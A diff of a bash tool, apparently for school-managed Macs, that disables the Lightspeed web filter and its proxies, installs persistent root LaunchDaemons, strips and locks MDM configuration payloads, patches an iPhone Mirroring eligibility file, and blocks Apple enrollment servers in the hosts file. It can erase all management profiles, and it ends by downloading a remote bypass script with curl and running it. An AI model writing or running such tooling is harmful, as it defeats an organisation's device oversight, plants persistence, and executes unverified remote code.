@@ -1,41 +1,37 @@
 #!/bin/bash
 
-# Define Colors
+# --- COLORS ---
 C_RESET='\033[0m'
-C_RED='\033[0;31m'
-C_GREEN='\033[0;32m'
-C_YELLOW='\033[0;33m'
-C_BLUE='\033[0;34m'
-C_PURPLE='\033[0;35m'
-C_CYAN='\033[0;36m'
+C_RED='\033[1;31m'
+C_GREEN='\033[1;32m'
+C_YELLOW='\033[1;33m'
+C_BLUE='\033[1;34m'
+C_PURPLE='\033[1;35m'
+C_CYAN='\033[1;36m'
+C_WHITE='\033[1;37m'
 
-printf "${C_CYAN}==================================================${C_RESET}\n"
-printf "${C_CYAN}   Lightspeed Takeover & MDM Bypass Menu          ${C_RESET}\n"
-printf "${C_CYAN}==================================================${C_RESET}\n"
-printf "${C_GREEN}1) Stop and Exit${C_RESET}\n"
-printf "${C_GREEN}2) Bypass MDM + Kill Lightspeed${C_RESET}\n"
-printf "${C_GREEN}3) Bypass MDM + Kill Lightspeed + Remove iPhone Mirroring Block${C_RESET}\n"
-printf "${C_PURPLE}4) Bypass MDM + Kill Lightspeed + Custom Profile Remover (Advanced User Caution)${C_RESET}\n"
-printf "${C_RED}5) Erasure (Nuclear Option - removes all profiles)${C_RESET}\n"
-printf "${C_CYAN}==================================================${C_RESET}\n"
+clear
+printf "${C_CYAN}=====================================================${C_RESET}\n"
+printf "${C_WHITE}   🚀 ULTIMATE MDM & LIGHTSPEED TAKEOVER (v11) 🚀    ${C_RESET}\n"
+printf "${C_CYAN}=====================================================${C_RESET}\n"
+printf "${C_GREEN}1) AUTO-NUKE (Kill Lightspeed, Strip Blocks, Bypass MDM)${C_RESET}\n"
+printf "${C_GREEN}2) CUSTOM STRIP (Advanced - manually pick payloads)${C_RESET}\n"
+printf "${C_GREEN}3) REMOVE IPHONE MIRRORING BLOCK (Patch System & MDM)${C_RESET}\n"
+printf "${C_RED}4) NUCLEAR OPTION (Erase ALL profiles)${C_RESET}\n"
+printf "${C_YELLOW}5) EXIT${C_RESET}\n"
+printf "${C_CYAN}=====================================================${C_RESET}\n"
 
-read -p "$(printf "${C_YELLOW}Please enter your choice [1-5]: ${C_RESET}")" menu_choice
+read -p "$(printf "${C_WHITE}Select an option [1-5]: ${C_RESET}")" menu_choice
 
-if [ "$menu_choice" == "1" ]; then
-    printf "${C_RED}Exiting...${C_RESET}\n"
+if [ "$menu_choice" == "5" ]; then
     exit 0
-elif [[ "$menu_choice" =~ ^[2-5]$ ]]; then
-    printf "${C_GREEN}Continuing with selected option...${C_RESET}\n"
-else
-    printf "${C_RED}Invalid choice. Exiting.${C_RESET}\n"
+elif ! [[ "$menu_choice" =~ ^[1-4]$ ]]; then
+    printf "${C_RED}Invalid choice.${C_RESET}\n"
     exit 1
 fi
 
-printf "\n${C_CYAN}==================================================${C_RESET}\n"
-printf "${C_CYAN} 1. Installing Lightspeed Auto-Killer (Daemon)    ${C_RESET}\n"
-printf "${C_CYAN}==================================================${C_RESET}\n"
-
-printf "${C_BLUE}Detecting Data Volume...${C_RESET}\n"
+# --- ENVIRONMENT DETECTION ---
+printf "\n${C_BLUE}[*] Detecting Environment...${C_RESET}\n"
 for disk in $(diskutil list | grep "APFS Volume" | grep -v "Recovery" | awk '{print $NF}'); do
     diskutil mount "$disk" >/dev/null 2>&1
 done
@@ -49,172 +45,192 @@ for vol in /Volumes/*; do
 done
 
 if [ -z "$DATA_VOL" ]; then
-    printf "${C_RED}❌ Could not find the Data volume. Exiting.${C_RESET}\n"
+    printf "${C_RED}❌ Critical Error: Could not find the Data volume.${C_RESET}\n"
     exit 1
 fi
-printf "${C_GREEN}✅ Found Data Volume at: $DATA_VOL${C_RESET}\n"
+mount -uw "$DATA_VOL" 2>/dev/null
+printf "${C_GREEN}✅ Data Volume: $DATA_VOL${C_RESET}\n"
 
-# Bulletproof Profile Finding Logic
-printf "${C_BLUE}Locating MDM Profiles...${C_RESET}\n"
 PROFILE_DIR="$DATA_VOL/private/var/db/ConfigurationProfiles"
-if [ ! -d "$PROFILE_DIR" ]; then
-    PROFILE_DIR=$(find /Volumes -type d -name "ConfigurationProfiles" 2>/dev/null | head -n 1)
-fi
+MDM_FILE=$(find "$PROFILE_DIR" -name "MDM_ComputerPrefs.plist" 2>/dev/null | head -n 1)
 
-MDM_FILE=$(find "$PROFILE_DIR" -name "*.plist" 2>/dev/null | head -n 1)
-
-if [ -z "$MDM_FILE" ]; then
-    printf "${C_RED}❌ Could not find any MDM profile files.${C_RESET}\n"
-    exit 1
-fi
-printf "${C_GREEN}✅ Found MDM Profile: $(basename "$MDM_FILE")${C_RESET}\n"
-
-# 1. Create the script that will run on boot
-cat << 'EOF' > "$DATA_VOL/private/var/root/kill-ls.sh"
+# --- FORTRESS DEPLOYMENT (Runs for options 1, 2, and 3) ---
+if [[ "$menu_choice" == "1" || "$menu_choice" == "2" || "$menu_choice" == "3" ]]; then
+    printf "\n${C_BLUE}[*] Deploying Immortal Guardians...${C_RESET}\n"
+    
+    # 1. Lightspeed Killer
+    cat << 'EOF' > "$DATA_VOL/private/var/root/kill-ls.sh"
 #!/bin/bash
-sleep 20
-/usr/bin/pkill -9 lsfilter
-/usr/bin/pkill -9 mobilefilter
-/bin/launchctl bootout system /Library/LaunchDaemons/com.lightspeedsystems.lsfilter.plist
-/bin/launchctl disable system/com.lightspeedsystems.lsfilter
-/usr/sbin/networksetup -setautoproxystate "Wi-Fi" off
-/usr/sbin/networksetup -setwebproxystate "Wi-Fi" off
-/usr/sbin/networksetup -setsecurewebproxystate "Wi-Fi" off
-/usr/bin/killall -HUP configd
-/usr/bin/dscacheutil -flushcache
-/usr/bin/killall -HUP mDNSResponder
-/bin/rm -f /Library/LaunchDaemons/com.custom.killls.plist
-/bin/rm -f /private/var/root/kill-ls.sh
+/usr/bin/pkill -9 lsfilter 2>/dev/null
+/usr/bin/pkill -9 mobilefilter 2>/dev/null
+/bin/launchctl bootout system /Library/LaunchDaemons/com.lightspeedsystems.lsfilter.plist 2>/dev/null
+/bin/launchctl disable system/com.lightspeedsystems.lsfilter 2>/dev/null
+/usr/sbin/networksetup -setautoproxystate "Wi-Fi" off 2>/dev/null
+/usr/sbin/networksetup -setwebproxystate "Wi-Fi" off 2>/dev/null
+/usr/sbin/networksetup -setsecurewebproxystate "Wi-Fi" off 2>/dev/null
+/usr/bin/killall -HUP configd 2>/dev/null
+/usr/bin/dscacheutil -flushcache 2>/dev/null
+/usr/bin/killall -HUP mDNSResponder 2>/dev/null
 EOF
+    chmod +x "$DATA_VOL/private/var/root/kill-ls.sh"
 
-chmod +x "$DATA_VOL/private/var/root/kill-ls.sh"
-
-# 2. Create the LaunchDaemon
-cat << 'EOF' > "$DATA_VOL/Library/LaunchDaemons/com.custom.killls.plist"
+    cat << 'EOF' > "$DATA_VOL/Library/LaunchDaemons/com.custom.killls.plist"
 <?xml version="1.0" encoding="UTF-8"?>
 <!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
 <plist version="1.0">
 <dict>
-    <key>Label</key>
-    <string>com.custom.killls</string>
+    <key>Label</key><string>com.custom.killls</string>
     <key>ProgramArguments</key>
-    <array>
-        <string>/bin/bash</string>
-        <string>/private/var/root/kill-ls.sh</string>
-    </array>
-    <key>RunAtLoad</key>
-    <true/>
+    <array><string>/bin/bash</string><string>/private/var/root/kill-ls.sh</string></array>
+    <key>RunAtLoad</key><true/>
+    <key>StartInterval</key><integer>15</integer>
+    <key>KeepAlive</key><true/>
 </dict>
 </plist>
 EOF
 
-printf "${C_GREEN}✅ Auto-Killer installed successfully.${C_RESET}\n"
+    # 2. The Ultimate MDM/iPhone Mirroring Guardian (Runs constantly in the background)
+    cat << 'EOF' > "$DATA_VOL/private/var/root/guard-mdm.sh"
+#!/bin/bash
 
-if [ "$menu_choice" == "3" ]; then
-    printf "\n${C_CYAN}==================================================${C_RESET}\n"
-    printf "${C_CYAN} Removing iPhone Mirroring Block Profile          ${C_RESET}\n"
-    printf "${C_CYAN}==================================================${C_RESET}\n"
+# --- PART 1: Patch iPhone Mirroring System Eligibility ---
+ELIG_FILE=$(find /Volumes -name "eligibility.plist" -path "*os_eligibility*" 2>/dev/null | head -n 1)
+if [ -n "$ELIG_FILE" ]; then
+    chflags nouchg "$ELIG_FILE" 2>/dev/null
+    plutil -convert xml1 "$ELIG_FILE" 2>/dev/null
+    /usr/libexec/PlistBuddy -c "Add :AppleInternal bool true" "$ELIG_FILE" 2>/dev/null
+    /usr/libexec/PlistBuddy -c "Set :AppleInternal true" "$ELIG_FILE" 2>/dev/null
+    /usr/libexec/PlistBuddy -c "Add :DeviceRegion string US" "$ELIG_FILE" 2>/dev/null
+    /usr/libexec/PlistBuddy -c "Set :DeviceRegion US" "$ELIG_FILE" 2>/dev/null
+    chflags uchg "$ELIG_FILE" 2>/dev/null
+fi
+
+# --- PART 2: Strip MDM Payloads ---
+FILE=$(find /Volumes -name "MDM_ComputerPrefs.plist" 2>/dev/null | head -n 1)
+if [ -n "$FILE" ]; then
+    TEMP="/private/var/root/temp_mdm.plist"
+    plutil -convert xml1 -o "$TEMP" "$FILE" 2>/dev/null
+    chflags nouchg "$FILE" 2>/dev/null
     
-    chflags nouchg "$MDM_FILE" 2>/dev/null
-    
-    FOUND=0
     j=0
-    INDICES_TO_DELETE=()
-    
-    printf "${C_BLUE}Scanning inside the MDM bundle...${C_RESET}\n"
-    
-    while /usr/libexec/PlistBuddy -c "Print :PayloadContent:$j" "$MDM_FILE" >/dev/null 2>&1; do
-        p_name=$(/usr/libexec/PlistBuddy -c "Print :PayloadContent:$j:PayloadDisplayName" "$MDM_FILE" 2>/dev/null)
-        p_id=$(/usr/libexec/PlistBuddy -c "Print :PayloadContent:$j:PayloadIdentifier" "$MDM_FILE" 2>/dev/null)
-        
-        if [[ "$p_name" == *"iPhone"* ]] || [[ "$p_name" == *"Mirroring"* ]] || [[ "$p_id" == *"14CE4B3F"* ]]; then
-            FOUND=1
-            INDICES_TO_DELETE+=($j)
+    DEL=()
+    while /usr/libexec/PlistBuddy -c "Print :PayloadContent:$j" "$TEMP" >/dev/null 2>&1; do
+        DUMP=$(/usr/libexec/PlistBuddy -c "Print :PayloadContent:$j" "$TEMP" 2>/dev/null)
+        # Strip iPhone Block and Lightspeed
+        if echo "$DUMP" | grep -qiE "iphone|mirror|lightspeed|sophos"; then 
+            DEL+=($j)
         fi
         ((j++))
     done
-
-    if [ $FOUND -eq 1 ]; then
-        sorted=($(for i in "${INDICES_TO_DELETE[@]}"; do echo $i; done | sort -rn))
-        for idx in "${sorted[@]}"; do
-            /usr/libexec/PlistBuddy -c "Delete :PayloadContent:$idx" "$MDM_FILE"
-        done
-        chflags uchg "$MDM_FILE" 2>/dev/null
-        printf "${C_GREEN}✅ iPhone Mirroring Block removed and locked against reinstallation.${C_RESET}\n"
-    else
-        printf "${C_RED}❌ Could not find the iPhone Mirroring Block profile inside the file.${C_RESET}\n"
-    fi
-
-elif [ "$menu_choice" == "4" ]; then
-    printf "\n${C_PURPLE}==================================================${C_RESET}\n"
-    printf "${C_PURPLE} Scanning Individual Payloads inside Profiles     ${C_RESET}\n"
-    printf "${C_PURPLE}==================================================${C_RESET}\n"
     
+    if [ ${#DEL[@]} -gt 0 ]; then
+        sorted=($(for i in "${DEL[@]}"; do echo $i; done | sort -rn))
+        for idx in "${sorted[@]}"; do 
+            /usr/libexec/PlistBuddy -c "Delete :PayloadContent:$idx" "$TEMP"
+        done
+        cp "$TEMP" "$FILE"
+        chflags uchg "$FILE" 2>/dev/null
+    fi
+    rm -f "$TEMP"
+fi
+EOF
+    chmod +x "$DATA_VOL/private/var/root/guard-mdm.sh"
+
+    cat << 'EOF' > "$DATA_VOL/Library/LaunchDaemons/com.custom.guardmdm.plist"
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
+<plist version="1.0">
+<dict>
+    <key>Label</key><string>com.custom.guardmdm</string>
+    <key>ProgramArguments</key>
+    <array><string>/bin/bash</string><string>/private/var/root/guard-mdm.sh</string></array>
+    <key>RunAtLoad</key><true/>
+    <key>StartInterval</key><integer>30</integer>
+    <key>KeepAlive</key><true/>
+</dict>
+</plist>
+EOF
+    printf "${C_GREEN}✅ Guardians Installed (Active every 30s).${C_RESET}\n"
+fi
+
+
+# --- EXECUTE SPECIFIC OPTION LOGIC ---
+if [ "$menu_choice" == "1" ]; then
+    printf "\n${C_BLUE}[*] Blocking MDM Servers & Running Nuke...${C_RESET}\n"
+    HOSTS="$DATA_VOL/private/etc/hosts"
+    if [ -f "$HOSTS" ]; then
+        grep -v "deviceenrollment.apple.com" "$HOSTS" > "$HOSTS.tmp" 2>/dev/null && mv "$HOSTS.tmp" "$HOSTS"
+        echo "0.0.0.0 deviceenrollment.apple.com" >> "$HOSTS"
+        echo "0.0.0.0 mdmenrollment.apple.com" >> "$HOSTS"
+        echo "0.0.0.0 iprofiles.apple.com" >> "$HOSTS"
+        echo "0.0.0.0 relay.lsaccess.me" >> "$HOSTS"
+    fi
+    bash "$DATA_VOL/private/var/root/guard-mdm.sh"
+    printf "${C_GREEN}✅ Auto-Nuke Complete.${C_RESET}\n"
+
+elif [ "$menu_choice" == "2" ]; then
+    printf "\n${C_PURPLE}[*] Scanning Payloads...${C_RESET}\n"
+    TEMP="$DATA_VOL/private/var/root/temp_edit.plist"
+    plutil -convert xml1 -o "$TEMP" "$MDM_FILE" 2>/dev/null
     chflags nouchg "$MDM_FILE" 2>/dev/null
     
     j=0
-    while /usr/libexec/PlistBuddy -c "Print :PayloadContent:$j" "$MDM_FILE" >/dev/null 2>&1; do
-        p_name=$(/usr/libexec/PlistBuddy -c "Print :PayloadContent:$j:PayloadDisplayName" "$MDM_FILE" 2>/dev/null)
-        if [ -z "$p_name" ]; then
-            p_name=$(/usr/libexec/PlistBuddy -c "Print :PayloadContent:$j:PayloadIdentifier" "$MDM_FILE" 2>/dev/null)
-        fi
-        if [ -z "$p_name" ]; then
-            p_name="Unknown Payload $((j+1))"
-        fi
-        
+    while /usr/libexec/PlistBuddy -c "Print :PayloadContent:$j" "$TEMP" >/dev/null 2>&1; do
+        p_name=$(/usr/libexec/PlistBuddy -c "Print :PayloadContent:$j:PayloadDisplayName" "$TEMP" 2>/dev/null)
+        [ -z "$p_name" ] && p_name=$(/usr/libexec/PlistBuddy -c "Print :PayloadContent:$j:PayloadIdentifier" "$TEMP" 2>/dev/null)
+        [ -z "$p_name" ] && p_name="Unknown Payload $((j+1))"
         printf "${C_PURPLE}$((j+1))) $p_name${C_RESET}\n"
         ((j++))
     done
     
-    if [ "$j" -eq 0 ]; then
-        printf "${C_RED}No payloads found in the MDM profile.${C_RESET}\n"
-    else
-        printf "${C_CYAN}--------------------------------------------------${C_RESET}\n"
-        read -p "$(printf "${C_YELLOW}Enter numbers to delete (e.g., 1,3), or press Enter to skip: ${C_RESET}")" selection
-        
+    if [ "$j" -gt 0 ]; then
+        read -p "$(printf "${C_YELLOW}Enter numbers to delete (e.g., 1, 3-5): ${C_RESET}")" selection
         if [ -n "$selection" ]; then
-            IFS=',' read -ra ADDR <<< "$selection"
             ZERO_BASED=()
-            for num in "${ADDR[@]}"; do
-                num=$(echo "$num" | xargs)
-                if [[ "$num" =~ ^[0-9]+$ ]]; then
-                    ZERO_BASED+=($((num - 1)))
+            IFS=',' read -ra ADDR <<< "$selection"
+            for part in "${ADDR[@]}"; do
+                part=$(echo "$part" | xargs)
+                if [[ "$part" =~ ^[0-9]+$ ]]; then ZERO_BASED+=($((part - 1))); fi
+                if [[ "$part" =~ ^([0-9]+)-([0-9]+)$ ]]; then
+                    for (( r=${BASH_REMATCH[1]}; r<=${BASH_REMATCH[2]}; r++ )); do ZERO_BASED+=($((r - 1))); done
                 fi
             done
-            
-            if [ ${#ZERO_BASED[@]} -gt 0 ]; then
-                sorted=($(for i in "${ZERO_BASED[@]}"; do echo $i; done | sort -rn))
-                for idx in "${sorted[@]}"; do
-                    if [ "$idx" -ge 0 ] && [ "$idx" -lt "$j" ]; then
-                        printf "${C_BLUE}Removing payload $((idx+1))...${C_RESET}\n"
-                        /usr/libexec/PlistBuddy -c "Delete :PayloadContent:$idx" "$MDM_FILE"
-                    fi
-                done
-                chflags uchg "$MDM_FILE" 2>/dev/null
-                printf "${C_GREEN}✅ Selected items removed and file locked.${C_RESET}\n"
-            else
-                printf "${C_RED}Invalid numbers entered. Skipping.${C_RESET}\n"
-            fi
-        else
-            printf "${C_YELLOW}Skipping deletion.${C_RESET}\n"
+            sorted=($(for i in "${ZERO_BASED[@]}"; do echo $i; done | sort -rn))
+            for idx in "${sorted[@]}"; do
+                if [ "$idx" -ge 0 ] && [ "$idx" -lt "$j" ]; then 
+                    /usr/libexec/PlistBuddy -c "Delete :PayloadContent:$idx" "$TEMP"
+                fi
+            done
+            cp "$TEMP" "$MDM_FILE"
+            chflags uchg "$MDM_FILE" 2>/dev/null
+            printf "${C_GREEN}✅ Selected items removed and locked.${C_RESET}\n"
         fi
     fi
+    rm -f "$TEMP"
 
-elif [ "$menu_choice" == "5" ]; then
-    printf "\n${C_RED}==================================================${C_RESET}\n"
-    printf "${C_RED} ☢️ Erasure (Nuclear Option)                       ${C_RESET}\n"
-    printf "${C_RED} Removing ALL Management Settings                 ${C_RESET}\n"
-    printf "${C_RED}==================================================${C_RESET}\n"
+elif [ "$menu_choice" == "3" ]; then
+    printf "\n${C_CYAN}[*] Removing iPhone Mirroring Block (System + MDM)...${C_RESET}\n"
+    # The Guardians we installed above already contain the code to patch 
+    # the eligibility file and strip the MDM payload. We just run it manually once here.
+    bash "$DATA_VOL/private/var/root/guard-mdm.sh"
+    printf "${C_GREEN}✅ iPhone Mirroring eligibility patched and MDM payload removed.${C_RESET}\n"
+
+elif [ "$menu_choice" == "4" ]; then
+    printf "\n${C_RED}[*] ☢️ ERASING ALL PROFILES...${C_RESET}\n"
     rm -rf "$PROFILE_DIR"
     mkdir -p "$PROFILE_DIR/Settings"
     touch "$PROFILE_DIR/Settings/.profilesAreInstalled"
-    printf "${C_GREEN}✅ ALL management profiles and settings have been erased.${C_RESET}\n"
+    printf "${C_GREEN}✅ ALL profiles erased.${C_RESET}\n"
 fi
 
-printf "\n${C_CYAN}==================================================${C_RESET}\n"
-printf "${C_CYAN} 2. Running MDM Bypass (assafdori)                ${C_RESET}\n"
-printf "${C_CYAN}==================================================${C_RESET}\n"
-
+# --- FINAL STEP: ASSAFDORI BYPASS ---
+printf "\n${C_BLUE}[*] Launching MDM Bypass (Assafdori)...${C_RESET}\n"
+printf "${C_YELLOW}Press Enter on the prompts to use defaults (Apple / 1234).${C_RESET}\n\n"
+sleep 2
 curl -sL https://raw.githubusercontent.com/assafdori/bypass-mdm/main/bypass-mdm-v2.sh -o /tmp/bypass-mdm.sh
 chmod +x /tmp/bypass-mdm.sh
 /tmp/bypass-mdm.sh
+
+printf "\n${C_CYAN}======================================================${C_RESET}\n"
+printf "${C_GREEN}🏆 SCRIPT COMPLETE. REBOOT YOUR MAC NOW.${C_RESET}\n"
+printf "${C_CYAN}======================================================${C_RESET}\n"
